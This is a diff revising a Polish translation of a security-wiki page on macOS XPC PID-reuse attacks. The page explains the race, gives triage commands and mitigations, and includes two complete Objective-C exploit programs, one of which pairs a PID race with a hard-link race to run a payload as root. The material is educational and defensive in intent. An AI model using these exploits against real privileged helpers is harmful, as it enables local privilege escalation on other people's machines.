@@ -1,48 +1,50 @@
-# Ponowne użycie PID
+# <span class="translation-source-anchor" id="macos-pid-reuse"></span>Ponowne użycie PID w macOS
 
 {{#include ../../../../../../banners/hacktricks-training.md}}
 
-## Ponowne użycie PID
+## <span class="translation-source-anchor" id="pid-reuse"></span>Ponowne użycie PID
 
-Gdy **usługa XPC** systemu macOS uwierzytelnia wywołującego, rozwiązując jego **PID** zamiast używać poświadczeń powiązanych z odebraną wiadomością, może być podatna na atak polegający na ponownym użyciu PID. Praktyczny prymityw nie polega na oczekiwaniu na przepełnienie przestrzeni nazw PID: attacker wysyła żądanie XPC, a następnie natychmiast wywołuje **`posix_spawn(NULL, target_binary, NULL, &attr, target_argv, environ)`** z opcją `POSIX_SPAWN_SETEXEC`, zastępując obraz procesu attackera **dozwolonym plikiem binarnym przy zachowaniu PID**.<sup>[[1]](#references)[[2]](#references)</sup>
+Gdy usługa **XPC** w macOS uwierzytelnia wywołującego, odwołując się do jego **PID** zamiast użyć danych uwierzytelniających powiązanych z odebraną wiadomością, może być podatna na atak polegający na ponownym użyciu PID. Praktyczna metoda nie polega na czekaniu, aż przestrzeń nazw PID się zawinie: atakujący wysyła żądanie XPC i natychmiast wywołuje **`posix_spawn(NULL, target_binary, NULL, &attr, target_argv, environ)`** z `POSIX_SPAWN_SETEXEC`, zastępując obraz procesu atakującego **dozwolonym plikiem binarnym przy zachowaniu PID**.<sup>[[1]](#references)[[2]](#references)</sup>
 
-Jeśli serwer pobierze żądanie z kolejki, a dopiero potem powiąże ten numeryczny PID z aktywnym procesem w celu sprawdzenia podpisu kodu, entitlementu, ścieżki lub procesu nadrzędnego, zobaczy zastępczy plik binarny zamiast procesu, który wysłał wiadomość. `POSIX_SPAWN_START_SUSPENDED` utrzymuje zaufany proces zastępczy aktywny i stabilny podczas wykonywania przez serwer sprawdzenia.<sup>[[1]](#references)[[2]](#references)</sup>
+Jeśli serwer odbiera żądanie, a dopiero potem rozwiązuje ten liczbowy PID do działającego procesu na potrzeby sprawdzenia podpisu kodu, uprawnień, ścieżki lub procesu nadrzędnego, zobaczy proces zastępczy zamiast procesu, który wysłał wiadomość. `POSIX_SPAWN_START_SUSPENDED` utrzymuje zaufany proces zastępczy przy życiu i w stabilnym stanie, gdy serwer przeprowadza weryfikację.<sup>[[1]](#references)[[2]](#references)</sup>
 
-### Co jest faktycznie wyścigiem
+### <span class="translation-source-anchor" id="what-is-actually-raced"></span>Co tak naprawdę podlega wyścigowi
 
-Podatna sekwencja to **TOCTOU tożsamości wiadomości**, a nie po prostu „PID-y mogą się powtarzać”:<sup>[[1]](#references)[[2]](#references)</sup>
+Podatna sekwencja to **wyścig TOCTOU dotyczący tożsamości wiadomości**, a nie po prostu „PID-y mogą się powtarzać”:<sup>[[1]](#references)[[2]](#references)</sup>
 
-1. Proces attackera ustanawia lub wznawia połączenie XPC i umieszcza uprzywilejowane żądanie w kolejce.
-2. Zanim usługa przekształci PID połączenia w `SecCodeRef` lub inny obiekt procesu, attacker nakłada na ten sam proces zatwierdzony plik wykonywalny za pomocą `POSIX_SPAWN_SETEXEC`.
-3. Usługa weryfikuje zatwierdzony obraz aktualnie powiązany z tym PID, a następnie obsługuje znajdujące się już w kolejce żądanie kontrolowane przez attackera.
+1. Proces atakującego nawiązuje lub wznawia połączenie XPC i umieszcza żądanie uprzywilejowane w kolejce.
+2. Zanim usługa przekształci PID połączenia w `SecCodeRef` lub inny obiekt procesu, atakujący zastępuje obraz tego samego procesu zatwierdzonym plikiem wykonywalnym za pomocą `POSIX_SPAWN_SETEXEC`.
+3. Usługa weryfikuje zatwierdzony obraz aktualnie przypisany do tego PID, a następnie obsługuje już umieszczone w kolejce żądanie kontrolowane przez atakującego.
 
-Każdy most PID w przepływie danych autoryzacji jest podejrzany: `-[NSXPCConnection processIdentifier]`, `xpc_connection_get_pid` lub `audit_token_to_pid`, po których następują `SecCodeCopyGuestWithAttributes`/`kSecGuestAttributePid`, `proc_pidpath`, `NSRunningApplication(processIdentifier:)` lub niestandardowy verifier podpisu. Samo użycie PID wyłącznie do logowania nie wystarcza; należy potwierdzić, że dociera on do decyzji allow/deny. Sprawdź również ścieżki błędów: próba wyszukania na podstawie audit tokena w pierwszej kolejności, ale **powrót do PID w razie niepowodzenia**, przywraca ten sam wyścig. Ten wzorzec fallback pojawił się w analizie uprzywilejowanych usług XPC firmy Intego z 2026 roku.<sup>[[3]](#references)</sup>
+Każdy mostek PID w przepływie danych autoryzacji jest podejrzany: `-[NSXPCConnection processIdentifier]`, `xpc_connection_get_pid` lub `audit_token_to_pid`, po których następuje `SecCodeCopyGuestWithAttributes`/`kSecGuestAttributePid`, `proc_pidpath`, `NSRunningApplication(processIdentifier:)` lub niestandardowy weryfikator podpisu. Sam PID używany wyłącznie do logowania nie wystarczy; sprawdź, czy wpływa na decyzję o zezwoleniu lub odmowie. Sprawdź też ścieżki obsługi błędów: próba odwołania się najpierw do tokenu audytu, a następnie **przejście w razie niepowodzenia do PID** przywraca ten sam wyścig. Ten wzorzec awaryjny pojawił się w analizie z 2026 roku dotyczącej uprzywilejowanych usług XPC firmy Intego.<sup>[[3]](#references)</sup>
 
-### Szybki triage statyczny i dynamiczny
+### <span class="translation-source-anchor" id="fast-static-and-dynamic-triage"></span>Szybka analiza statyczna i dynamiczna
 
-Rozpocznij od handlera połączenia i prześledź każde wywołanie generujące PID aż do sprawdzeń podpisu kodu, entitlementu, ścieżki pliku wykonywalnego lub wersji. Te polecenia zapewniają szybki pierwszy przegląd potencjalnego helpera; nawet stripped binaries często ujawniają importowane symbole, selektory Objective-C lub strings diagnostyczne:<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Zacznij od obsługi połączenia i prześledź każde wywołanie zwracające PID aż do sprawdzania podpisu kodu, uprawnień, ścieżki pliku wykonywalnego lub wersji. Te polecenia pozwalają szybko wstępnie przeanalizować podejrzany program pomocniczy; w plikach binarnych pozbawionych symboli często nadal dostępne są importowane symbole, selektory Objective-C lub ciągi diagnostyczne:<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+
 ```bash
 BIN="/path/to/privileged/helper"
 nm -um "$BIN" 2>/dev/null | rg 'xpc_connection_get_pid|SecCodeCopyGuestWithAttributes'
 otool -ov "$BIN" 2>/dev/null | rg 'processIdentifier|auditToken|setCodeSigningRequirement'
 strings -a "$BIN" | rg -i 'guest.*pid|signature.*pid|process identifier|audit token|peer.*requirement'
 ```
-Podczas kontrolowanego testu przerwij lub zahookuj zarówno źródło PID, jak i jego weryfikator. Trafienie w `xpc_connection_get_pid` lub `-processIdentifier` jest tylko wskazówką; użyteczne dowody pojawiają się przy późniejszym wyszukaniu **tej samej liczby całkowitej** po odebraniu żądania. Frida może dodatkowo zahookować verifier specyficzny dla aplikacji oraz uprzywilejowany selector, aby zmierzyć, czy selector zostanie wykonany, gdy wyścig PID zakończy się powodzeniem.<sup>[[3]](#references)</sup>
 
-### Przykład Exploit
+Podczas kontrolowanego testu ustaw punkt przerwania lub podłącz funkcję przechwytującą zarówno do źródła PID, jak i jego weryfikatora. Trafienie w `xpc_connection_get_pid` lub `-processIdentifier` to tylko wskazówka; przydatnym dowodem jest późniejsze wyszukanie **tej samej liczby całkowitej** po odebraniu żądania. Frida może dodatkowo przechwytywać wywołania weryfikatora właściwego dla aplikacji i uprzywilejowanego selektora, aby sprawdzić, czy selektor zostanie wykonany, gdy wyścig PID zakończy się powodzeniem.<sup>[[3]](#references)</sup>
 
-Jeśli znajdziesz funkcję **`shouldAcceptNewConnection`** lub wywoływaną przez nią funkcję, która wywołuje **`processIdentifier`**, ale nie wywołuje **`auditToken`**, oznacza to z dużym prawdopodobieństwem, że **weryfikuje PID procesu**, a nie audit token.\
-Jak na przykład na tym obrazie (pochodzącym z reference):<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="exploit-example"></span>Przykład exploita
+
+Jeśli znajdziesz funkcję **`shouldAcceptNewConnection`** lub funkcję przez nią wywoływaną, która **wywołuje** **`processIdentifier`** , ale nie wywołuje **`auditToken`**. Najprawdopodobniej oznacza to, że **weryfikuje PID procesu** , a nie token audytu.\
+Na przykład na tym obrazie (zaczerpniętym z materiału referencyjnego):<sup>[[1]](#references)</sup>
 
 <figure><img src="../../../../../../images/image (306).png" alt="https://wojciechregula.blog/images/2020/04/pid.png"><figcaption></figcaption></figure>
 
-Sprawdź ten przykład Exploit (również pochodzący z reference), aby zobaczyć 2 części Exploit:<sup>[[1]](#references)</sup>
+Sprawdź ten przykładowy exploit (również zaczerpnięty z materiału referencyjnego), aby zobaczyć dwie jego części:<sup>[[1]](#references)</sup>
 
-- Jedna, która **generuje kilka forków**
-- **Każdy fork** będzie **wysyłać** **payload** do usługi XPC, wykonując **`posix_spawn`** zaraz po wysłaniu wiadomości.
+- Jedna **uruchamia kilka procesów potomnych**
+- **Każdy proces potomny** **wysyła** **ładunek** do usługi XPC, a zaraz po wysłaniu komunikatu wykonuje **`posix_spawn`** .
 
 > [!CAUTION]
-> Podczas wykonywania wyścigu z `fork()` z procesu Objective-C uruchom Exploit z wyeksportowanym `OBJC_DISABLE_INITIALIZE_FORK_SAFETY=YES` lub osadź marker `__objc_fork_ok`:
+> Podczas wyścigu z `fork()` z procesu Objective-C uruchom exploit ze zmienną `OBJC_DISABLE_INITIALIZE_FORK_SAFETY=YES` w środowisku lub osadź znacznik `__objc_fork_ok`:
 >
 > ```objectivec
 > asm(".section __DATA,__objc_fork_ok\n"
@@ -52,7 +54,8 @@ Sprawdź ten przykład Exploit (również pochodzący z reference), aby zobaczy�
 
 {{#tabs}}
 {{#tab name="NSTasks"}}
-Pierwsza opcja wykorzystująca **`NSTasks`** i argument do uruchomienia dzieci w celu wykorzystania RC
+Pierwsza opcja wykorzystuje **`NSTasks`** i argument do uruchomienia procesów potomnych w celu wykorzystania RC
+
 ```objectivec
 // Code from https://wojciechregula.blog/post/learn-xpc-exploitation-part-2-say-no-to-the-pid/
 // gcc -framework Foundation expl.m -o expl
@@ -99,69 +102,71 @@ extern char **environ;
 
 void child() {
 
-// send the XPC messages
-NSXPCInterface *remoteInterface = [NSXPCInterface interfaceWithProtocol:@protocol(ProtectionService)];
-NSXPCConnection *xpcConnection = [[NSXPCConnection alloc] initWithMachServiceName:MACH_SERVICE options:NSXPCConnectionPrivileged];
-xpcConnection.remoteObjectInterface = remoteInterface;
+    // send the XPC messages
+    NSXPCInterface *remoteInterface = [NSXPCInterface interfaceWithProtocol:@protocol(ProtectionService)];
+    NSXPCConnection *xpcConnection = [[NSXPCConnection alloc] initWithMachServiceName:MACH_SERVICE options:NSXPCConnectionPrivileged];
+    xpcConnection.remoteObjectInterface = remoteInterface;
 
-[xpcConnection resume];
-[xpcConnection.remoteObjectProxy restartOS];
+    [xpcConnection resume];
+    [xpcConnection.remoteObjectProxy restartOS];
 
-char target_binary[] = BINARY;
-char *target_argv[] = {target_binary, NULL};
-posix_spawnattr_t attr;
-posix_spawnattr_init(&attr);
-short flags;
-posix_spawnattr_getflags(&attr, &flags);
-flags |= (POSIX_SPAWN_SETEXEC | POSIX_SPAWN_START_SUSPENDED);
-posix_spawnattr_setflags(&attr, flags);
-posix_spawn(NULL, target_binary, NULL, &attr, target_argv, environ);
+    char target_binary[] = BINARY;
+    char *target_argv[] = {target_binary, NULL};
+    posix_spawnattr_t attr;
+    posix_spawnattr_init(&attr);
+    short flags;
+    posix_spawnattr_getflags(&attr, &flags);
+    flags |= (POSIX_SPAWN_SETEXEC | POSIX_SPAWN_START_SUSPENDED);
+    posix_spawnattr_setflags(&attr, flags);
+    posix_spawn(NULL, target_binary, NULL, &attr, target_argv, environ);
 }
 
 bool create_nstasks() {
 
-NSString *exec = [[NSBundle mainBundle] executablePath];
-NSTask *processes[RACE_COUNT];
+    NSString *exec = [[NSBundle mainBundle] executablePath];
+    NSTask *processes[RACE_COUNT];
 
-for (int i = 0; i < RACE_COUNT; i++) {
-processes[i] = [NSTask launchedTaskWithLaunchPath:exec arguments:@[ @"imanstask" ]];
-}
+    for (int i = 0; i < RACE_COUNT; i++) {
+        processes[i] = [NSTask launchedTaskWithLaunchPath:exec arguments:@[ @"imanstask" ]];
+    }
 
-int i = 0;
-struct timespec ts = {
-.tv_sec = 0,
-.tv_nsec = 500 * 1000000,
-};
+    int i = 0;
+    struct timespec ts = {
+        .tv_sec = 0,
+        .tv_nsec = 500 * 1000000,
+    };
 
-nanosleep(&ts, NULL);
-if (++i > 4) {
-for (int i = 0; i < RACE_COUNT; i++) {
-[processes[i] terminate];
-}
-return false;
-}
+    nanosleep(&ts, NULL);
+    if (++i > 4) {
+        for (int i = 0; i < RACE_COUNT; i++) {
+            [processes[i] terminate];
+        }
+        return false;
+    }
 
-return true;
+    return true;
 }
 
 int main(int argc, const char * argv[]) {
 
-if(argc > 1) {
-// called from the NSTasks
-child();
+    if(argc > 1) {
+        // called from the NSTasks
+        child();
 
-} else {
-NSLog(@"Starting the race");
-create_nstasks();
-}
+    } else {
+        NSLog(@"Starting the race");
+        create_nstasks();
+    }
 
-return 0;
+    return 0;
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="fork"}}
-Ten przykład używa surowego **`fork`**, aby uruchomić **procesy potomne, które wykorzystają warunek wyścigu PID**, a następnie wykorzystuje **inny warunek wyścigu za pośrednictwem Hard linku:**
+Ten przykład używa bezpośrednio **`fork`** do uruchamiania **procesów potomnych, które wykorzystują warunek wyścigu PID** , a następnie wykorzystuje **inny warunek wyścigu za pomocą dowiązania twardego:**
+
 ```objectivec
 // export OBJC_DISABLE_INITIALIZE_FORK_SAFETY=YES
 // gcc -framework Foundation expl.m -o expl
@@ -179,172 +184,175 @@ Ten przykład używa surowego **`fork`**, aby uruchomić **procesy potomne, któ
 bool pwned = false;
 
 /**
-* Continuously overwrite the contents of the 'hard_link' file in a race condition to make the
-* XPC service verify the legit binary and then execute as root out payload.
-*/
+ * Continuously overwrite the contents of the 'hard_link' file in a race condition to make the
+ * XPC service verify the legit binary and then execute as root out payload.
+ */
 void *check_race(void *arg) {
-while(!pwned) {
-// Overwrite with contents of the legit binary
-system("cat ./legit_bin > hard_link");
-usleep(50000);
+    while(!pwned) {
+        // Overwrite with contents of the legit binary
+        system("cat ./legit_bin > hard_link");
+        usleep(50000);
 
-// Overwrite with contents of the payload to execute
-// TODO: COMPILE YOUR OWN PAYLOAD BIN
-system("cat ./payload > hard_link");
-usleep(50000);
-}
-return NULL;
+        // Overwrite with contents of the payload to execute
+        // TODO: COMPILE YOUR OWN PAYLOAD BIN
+        system("cat ./payload > hard_link");
+        usleep(50000);
+    }
+    return NULL;
 }
 
 void child_xpc_pid_rc_abuse(){
-// TODO: INDICATE A VALID BIN TO BYPASS SIGN VERIFICATION
-#define kValid "./Legit Updater.app/Contents/MacOS/Legit"
-extern char **environ;
+    // TODO: INDICATE A VALID BIN TO BYPASS SIGN VERIFICATION
+    #define kValid "./Legit Updater.app/Contents/MacOS/Legit"
+    extern char **environ;
 
-// Connect with XPC service
-// TODO: CHANGE THE ID OF THE XPC TO EXPLOIT
-NSString*  service_name = @"com.example.Helper";
-NSXPCConnection* connection = [[NSXPCConnection alloc] initWithMachServiceName:service_name options:0x1000];
-// TODO: CNAGE THE PROTOCOL NAME
-NSXPCInterface* interface = [NSXPCInterface interfaceWithProtocol:@protocol(HelperProtocol)];
-[connection setRemoteObjectInterface:interface];
-[connection resume];
+    // Connect with XPC service
+    // TODO: CHANGE THE ID OF THE XPC TO EXPLOIT
+    NSString*  service_name = @"com.example.Helper";
+    NSXPCConnection* connection = [[NSXPCConnection alloc] initWithMachServiceName:service_name options:0x1000];
+    // TODO: CNAGE THE PROTOCOL NAME
+    NSXPCInterface* interface = [NSXPCInterface interfaceWithProtocol:@protocol(HelperProtocol)];
+    [connection setRemoteObjectInterface:interface];
+    [connection resume];
 
-id obj = [connection remoteObjectProxyWithErrorHandler:^(NSError* error) {
-NSLog(@"[-] Something went wrong");
-NSLog(@"[-] Error: %@", error);
-}];
+    id obj = [connection remoteObjectProxyWithErrorHandler:^(NSError* error) {
+        NSLog(@"[-] Something went wrong");
+        NSLog(@"[-] Error: %@", error);
+    }];
 
-NSLog(@"obj: %@", obj);
-NSLog(@"conn: %@", connection);
+    NSLog(@"obj: %@", obj);
+    NSLog(@"conn: %@", connection);
 
-// Call vulenrable XPC function
-// TODO: CHANGE NAME OF FUNCTION TO CALL
-[obj DoSomething:^(_Bool b){
-NSLog(@"Response, %hdd", b);
-}];
+    // Call vulenrable XPC function
+    // TODO: CHANGE NAME OF FUNCTION TO CALL
+    [obj DoSomething:^(_Bool b){
+        NSLog(@"Response, %hdd", b);
+    }];
 
-// Change current process to the legit binary suspended
-char target_binary[] = kValid;
-char *target_argv[] = {target_binary, NULL};
-posix_spawnattr_t attr;
-posix_spawnattr_init(&attr);
-short flags;
-posix_spawnattr_getflags(&attr, &flags);
-flags |= (POSIX_SPAWN_SETEXEC | POSIX_SPAWN_START_SUSPENDED);
-posix_spawnattr_setflags(&attr, flags);
-posix_spawn(NULL, target_binary, NULL, &attr, target_argv, environ);
+    // Change current process to the legit binary suspended
+    char target_binary[] = kValid;
+    char *target_argv[] = {target_binary, NULL};
+    posix_spawnattr_t attr;
+    posix_spawnattr_init(&attr);
+    short flags;
+    posix_spawnattr_getflags(&attr, &flags);
+    flags |= (POSIX_SPAWN_SETEXEC | POSIX_SPAWN_START_SUSPENDED);
+    posix_spawnattr_setflags(&attr, flags);
+    posix_spawn(NULL, target_binary, NULL, &attr, target_argv, environ);
 }
 
 /**
-* Function to perform the PID race condition using children calling the XPC exploit.
-*/
+ * Function to perform the PID race condition using children calling the XPC exploit.
+ */
 void xpc_pid_rc_abuse() {
-#define RACE_COUNT 1
-extern char **environ;
-int pids[RACE_COUNT];
+    #define RACE_COUNT 1
+    extern char **environ;
+    int pids[RACE_COUNT];
 
-// Fork child processes to exploit
-for (int i = 0; i < RACE_COUNT; i++) {
-int pid = fork();
-if (pid == 0) {  // If a child process
-child_xpc_pid_rc_abuse();
-}
-printf("forked %d\n", pid);
-pids[i] = pid;
-}
+    // Fork child processes to exploit
+    for (int i = 0; i < RACE_COUNT; i++) {
+        int pid = fork();
+        if (pid == 0) {  // If a child process
+            child_xpc_pid_rc_abuse();
+        }
+        printf("forked %d\n", pid);
+        pids[i] = pid;
+    }
 
-// Wait for children to finish their tasks
-sleep(3);
+    // Wait for children to finish their tasks
+    sleep(3);
 
-// Terminate child processes
-for (int i = 0; i < RACE_COUNT; i++) {
-if (pids[i]) {
-kill(pids[i], 9);
-}
-}
+    // Terminate child processes
+    for (int i = 0; i < RACE_COUNT; i++) {
+        if (pids[i]) {
+            kill(pids[i], 9);
+        }
+    }
 }
 
 int main(int argc, const char * argv[]) {
-// Create and set execution rights to 'hard_link' file
-system("touch hard_link");
-system("chmod +x hard_link");
+    // Create and set execution rights to 'hard_link' file
+    system("touch hard_link");
+    system("chmod +x hard_link");
 
-// Create thread to exploit sign verification RC
-pthread_t thread;
-pthread_create(&thread, NULL, check_race, NULL);
+    // Create thread to exploit sign verification RC
+    pthread_t thread;
+    pthread_create(&thread, NULL, check_race, NULL);
 
-while(!pwned) {
-// Try creating 'download' directory, ignore errors
-system("mkdir download 2>/dev/null");
+    while(!pwned) {
+        // Try creating 'download' directory, ignore errors
+        system("mkdir download 2>/dev/null");
 
-// Create a hardlink
-// TODO: CHANGE NAME OF FILE FOR SIGN VERIF RC
-system("ln hard_link download/legit_bin");
+        // Create a hardlink
+        // TODO: CHANGE NAME OF FILE FOR SIGN VERIF RC
+        system("ln hard_link download/legit_bin");
 
-xpc_pid_rc_abuse();
-usleep(10000);
+        xpc_pid_rc_abuse();
+        usleep(10000);
 
-// The payload will generate this file if exploitation is successful
-if (access("/tmp/pwned", F_OK ) == 0) {
-pwned = true;
-}
-}
+        // The payload will generate this file if exploitation is successful
+        if (access("/tmp/pwned", F_OK ) == 0) {
+            pwned = true;
+        }
+    }
 
-return 0;
+    return 0;
 }
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-## Uczynienie race powtarzalnym
+## <span class="translation-source-anchor" id="making-the-race-reproducible"></span>Zapewnianie powtarzalności wyścigu
 
-Poniższe punkty dostrajania powtarzają się w działających exploitach ponownego użycia PID oraz w niedawnych testach uprzywilejowanych helperów:<sup>[[1]](#references)[[3]](#references)</sup>
+Poniższe wskazówki dotyczące dostrajania powtarzają się w działających exploitach wykorzystujących ponowne użycie PID oraz w niedawnych testach uprzywilejowanych programów pomocniczych:<sup>[[1]](#references)[[3]](#references)</sup>
 
-- Wyślij żądanie i natychmiast wywołaj `posix_spawn`; **nie** czekaj na odpowiedź. Żądanie musi być już umieszczone w kolejce, gdy wyszukiwanie PID przez serwer nastąpi po podmianie obrazu.
-- Używaj razem `POSIX_SPAWN_SETEXEC | POSIX_SPAWN_START_SUSPENDED`. Pierwsza flaga zachowuje PID procesu biorącego udział w race; druga zapobiega zakończeniu lub zmianie stanu prawidłowego celu przed walidacją.
-- Użyj kilku krótkotrwałych procesów biorących udział w race i ponawiaj całą sekwencję connection/request/exec. Optymalna liczba zależy od celu; nadmiar procesów potomnych może spowolnić usługę i pogorszyć dostępne okno czasowe.
-- Podmiana musi spełniać **całe** wymaganie serwera. Jeśli to możliwe, ponownie użyj prawidłowego binarnego pliku klienta i najpierw sprawdź jego designated requirement za pomocą `codesign -d -r- "/path/to/client.app"`.
-- Najpierw wywołaj nieszkodliwy exported selector lub metodę tylko do odczytu. Pozwala to rozdzielić pomyślne uwierzytelnienie od skutecznego wykorzystania późniejszego uprzywilejowanego primitive.
+- Wyślij żądanie i natychmiast wywołaj `posix_spawn`; **nie** czekaj na odpowiedź. Żądanie musi już znajdować się w kolejce, gdy serwer wyszukuje PID po podmianie obrazu.
+- Używaj razem `POSIX_SPAWN_SETEXEC | POSIX_SPAWN_START_SUSPENDED`. Pierwsza flaga zachowuje PID procesu biorącego udział w wyścigu; druga zapobiega zakończeniu działania lub zmianie stanu prawidłowego procesu docelowego przed walidacją.
+- Użyj kilku krótkotrwałych procesów biorących udział w wyścigu i ponawiaj całą sekwencję połączenia/żądania/wykonania. Optymalna liczba zależy od celu; nadmiar procesów potomnych może spowolnić usługę i pogorszyć warunki wyścigu.
+- Podmieniony plik musi spełniać **wszystkie** wymagania serwera. Jeśli to możliwe, użyj ponownie pliku binarnego prawidłowego klienta i najpierw sprawdź jego wyznaczone wymaganie za pomocą `codesign -d -r- "/path/to/client.app"`.
+- Najpierw wywołaj nieszkodliwy eksportowany selektor lub metodę tylko do odczytu. Dzięki temu można odróżnić skuteczne uwierzytelnienie od skutecznego wykorzystania późniejszego uprzywilejowanego prymitywu.
 
-## Unikanie mostu PID
+## <span class="translation-source-anchor" id="avoiding-the-pid-bridge"></span>Unikanie obejścia przez PID
 
-W macOS 13+ Foundation udostępnia `-[NSXPCConnection setCodeSigningRequirement:]`. Ustaw peer requirement dokładnie raz i **przed** `resume`; nieprawidłowo sformatowane ciągi requirement powodują wyjątek (lub fatal error w Swift), a wiadomość od peer, który nie spełnia requirement, unieważnia connection. Dzięki temu XPC może egzekwować code identity peer bez rozwiązywania PID przez kod aplikacji.<sup>[[6]](#references)</sup>
+W systemie macOS 13+ Foundation udostępnia `-[NSXPCConnection setCodeSigningRequirement:]`. Ustaw wymaganie dotyczące drugiej strony dokładnie raz i **przed** wywołaniem `resume`; nieprawidłowe ciągi wymagań powodują wyjątek (lub krytyczny błąd w Swift), a komunikat od drugiej strony, która nie spełnia wymagania, unieważnia połączenie. Dzięki temu XPC może egzekwować tożsamość kodu drugiej strony bez pobierania PID przez kod aplikacji.<sup>[[6]](#references)</sup>
+
 ```objectivec
 - (BOOL)listener:(NSXPCListener *)l shouldAcceptNewConnection:(NSXPCConnection *)c {
-@try {
-NSString *req = @"anchor apple generic and identifier \"com.example.client\" "
-@"and certificate leaf[subject.OU] = \"TEAMID\"";
-[c setCodeSigningRequirement:req];
-} @catch (NSException *e) {
-return NO;
-}
-c.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(Helper)];
-c.exportedObject = self;
-[c resume];
-return YES;
+    @try {
+        NSString *req = @"anchor apple generic and identifier \"com.example.client\" "
+                         @"and certificate leaf[subject.OU] = \"TEAMID\"";
+        [c setCodeSigningRequirement:req];
+    } @catch (NSException *e) {
+        return NO;
+    }
+    c.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(Helper)];
+    c.exportedObject = self;
+    [c resume];
+    return YES;
 }
 ```
-W przypadku nowoczesnego niskopoziomowego API listenera na macOS 26+ funkcja `xpc_listener_set_peer_requirement` stosuje zweryfikowany `xpc_peer_requirement_t`, gdy listener jest nieaktywny. XPC odrzuca żądania, które go nie spełniają; sesje peerów utworzone przez listener nie dziedziczą tego wymagania, dlatego należy również zastosować odpowiednie wymaganie sesji, gdy te sesje autoryzują uprzywilejowane operacje.<sup>[[7]](#references)</sup>
+
+W nowoczesnym niskopoziomowym API nasłuchiwania w systemie macOS 26+ funkcja `xpc_listener_set_peer_requirement` stosuje zweryfikowany obiekt `xpc_peer_requirement_t`, gdy nasłuchiwacz jest nieaktywny. XPC odrzuca żądania, które go nie spełniają; sesje drugiej strony utworzone przez nasłuchiwacz **nie** dziedziczą tego wymagania, dlatego należy również ustawić odpowiednie wymaganie dla sesji, gdy uprawniają one do wykonywania uprzywilejowanych operacji.<sup>[[7]](#references)</sup>
 
 > [!WARNING]
-> Nie próbuj tego „naprawiać”, kopiując token audytu, a następnie konwertując go z powrotem do PID-u na potrzeby właściwego wyszukania `SecCode`. Zachowaj tożsamość uzyskaną z tokenu audytu przez cały proces decyzyjny autoryzacji albo korzystaj z API wymagań peerów XPC od początku do końca.<sup>[[2]](#references)[[6]](#references)</sup> API tokenu audytu dotyczące całego połączenia mają również odrębną klasę race condition, omówioną w [macOS xpc_connection_get_audit_token Attack](macos-xpc_connection_get_audit_token-attack.md).
+> Nie „naprawiaj” tego, kopiując token audytu, a następnie konwertując go z powrotem na PID na potrzeby właściwego wyszukania `SecCode`. Zachowaj tożsamość wyprowadzoną z tokenu audytu aż do podjęcia decyzji o autoryzacji albo używaj interfejsu API wymagań dotyczących peera XPC na całej ścieżce.<sup>[[2]](#references)[[6]](#references)</sup> Interfejsy API tokenu audytu dla całego połączenia mają też odrębną klasę wyścigów, opisaną w [Atak na macOS xpc_connection_get_audit_token](macos-xpc_connection_get_audit_token-attack.md).
 
-## Inne przykłady
+## <span class="translation-source-anchor" id="other-examples"></span>Inne przykłady
 
-- [**Intego X9: Dlaczego Twój antywirus dla macOS nie powinien ufać PID-om**](https://blog.quarkslab.com/intego_lpe_macos_2.html) - LPE przeciwko uprzywilejowanemu helperowi antywirusa, który uwierzytelniał klientów na podstawie PID-u.<sup>[[3]](#references)</sup>
-- [**Wykorzystanie usługi GOG Galaxy XPC do eskalacji uprawnień w macOS**](https://www.ibm.com/think/x-force/exploiting-gog-galaxy-xpc-service-privilege-escalation-macos)<sup>[[4]](#references)</sup>
-- [**Rootpipe Reborn (część II)**](https://objective-see.org/blog/blog_0x41.html)<sup>[[5]](#references)</sup>
+- [**Intego X9: dlaczego Twój antywirus w macOS nie powinien ufać identyfikatorom PID**](https://blog.quarkslab.com/intego_lpe_macos_2.html) — LPE w uprzywilejowanym pomocniku programu antywirusowego, który uwierzytelniał klientów na podstawie PID.<sup>[[3]](#references)</sup>
+- [**Wykorzystanie usługi XPC GOG Galaxy do eskalacji uprawnień w macOS**](https://www.ibm.com/think/x-force/exploiting-gog-galaxy-xpc-service-privilege-escalation-macos)<sup>[[4]](#references)</sup>
+- [**Powrót Rootpipe (część II)**](https://objective-see.org/blog/blog_0x41.html)<sup>[[5]](#references)</sup>
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Nauka wykorzystywania XPC — część 2: Nie ufaj PID-owi!](https://wojciechregula.blog/post/learn-xpc-exploitation-part-2-say-no-to-the-pid/)
-- [2] [Nie ufaj PID-owi! Historie prostego błędu logicznego i miejsca, w którym można go znaleźć — Samuel Groß (WarCon 2018)](https://saelo.github.io/presentations/warcon18_dont_trust_the_pid.pdf)
-- [3] [Intego X9: Dlaczego Twój antywirus dla macOS nie powinien ufać PID-om](https://blog.quarkslab.com/intego_lpe_macos_2.html)
-- [4] [Wykorzystanie usługi GOG Galaxy XPC do eskalacji uprawnień w macOS](https://www.ibm.com/think/x-force/exploiting-gog-galaxy-xpc-service-privilege-escalation-macos)
-- [5] [Rootpipe Reborn (część II)](https://objective-see.org/blog/blog_0x41.html)
+- [1] [Nauka wykorzystywania XPC — część 2: powiedz „nie” PID-owi!](https://wojciechregula.blog/post/learn-xpc-exploitation-part-2-say-no-to-the-pid/)
+- [2] [Nie ufaj PID-owi! Opowieści o prostym błędzie logicznym i o tym, gdzie go znaleźć — Samuel Groß (WarCon 2018)](https://saelo.github.io/presentations/warcon18_dont_trust_the_pid.pdf)
+- [3] [Intego X9: dlaczego Twój antywirus w macOS nie powinien ufać identyfikatorom PID](https://blog.quarkslab.com/intego_lpe_macos_2.html)
+- [4] [Wykorzystanie usługi XPC GOG Galaxy do eskalacji uprawnień w macOS](https://www.ibm.com/think/x-force/exploiting-gog-galaxy-xpc-service-privilege-escalation-macos)
+- [5] [Powrót Rootpipe (część II)](https://objective-see.org/blog/blog_0x41.html)
 - [6] [Apple Developer — `NSXPCConnection.setCodeSigningRequirement`](https://developer.apple.com/documentation/foundation/nsxpcconnection/setcodesigningrequirement(_:))
 - [7] [Apple Developer — `xpc_listener_set_peer_requirement`](https://developer.apple.com/documentation/xpc/xpc_listener_set_peer_requirement)
 
